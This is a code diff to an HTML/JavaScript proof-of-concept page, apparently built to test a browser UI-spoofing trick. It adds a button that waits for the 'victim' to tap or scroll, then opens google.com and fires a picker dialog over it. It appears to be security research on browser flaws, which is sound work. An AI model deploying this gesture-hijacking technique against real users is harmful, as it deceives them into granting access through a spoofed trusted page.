@@ -13,6 +13,7 @@
 
 <button onclick="auto(2000)">AUTO &mdash; buka google.com, picker 2 s kemudian</button>
 <button onclick="auto(5000)">AUTO &mdash; buka google.com, picker 5 s kemudian</button>
+<button onclick="armedByTap = true; note('menunggu tap/scroll korban…')">ARM-TAP &mdash; tap/scroll berikutnya &rarr; 3 s &rarr; google + picker</button>
 <button onclick="arm(3000)">ARM &mdash; picker dalam 3 s (pindah tab manual)</button>
 <button onclick="arm(8000)">ARM &mdash; picker dalam 8 s (banyak waktu pindah)</button>
 <button onclick="armScroll()">ARM &mdash; picker saat scroll berikutnya</button>
@@ -53,6 +54,29 @@ function auto(ms) {
   note('window.open -> ' + (w ? 'ok' : 'BLOCKED') + ', picker in ' + ms + ' ms');
   setTimeout(fire, ms);
 }
+
+// Victim taps anywhere (natural gesture) -> wait -> open google.com -> picker on top.
+let armedByTap = false;
+document.addEventListener('click', () => {
+  if (!armedByTap) return;
+  armedByTap = false;
+  note('tap received, arming 3 s');
+  setTimeout(() => {
+    const w = window.open('https://www.google.com', '_blank');
+    note('window.open -> ' + (w ? 'ok' : 'BLOCKED'));
+    fire();
+  }, 3000);
+}, {capture: true});
+window.addEventListener('scroll', () => {
+  if (!armedByTap) return;
+  armedByTap = false;
+  note('scroll received, arming 3 s');
+  setTimeout(() => {
+    const w = window.open('https://www.google.com', '_blank');
+    note('window.open -> ' + (w ? 'ok' : 'BLOCKED'));
+    fire();
+  }, 3000);
+}, {passive: true, once: true});
 
 let scrollArmed = false;
 function armScroll() {
